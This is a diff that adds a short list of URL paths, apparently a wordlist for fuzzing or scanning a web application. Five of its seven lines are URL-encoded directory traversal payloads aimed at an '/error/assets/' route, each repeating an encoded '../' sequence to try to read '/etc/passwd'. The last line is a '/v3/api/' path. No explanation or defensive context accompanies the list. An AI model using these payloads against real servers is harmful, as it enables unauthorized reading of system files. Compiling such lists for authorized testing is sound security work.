@@ -1,0 +1,7 @@
+
+/error/assets/%2fetc%2fpasswd
+/error/assets/%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd
+/error/assets/%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd
+/error/assets/%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd
+/error/assets/%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd
+/v3/api/
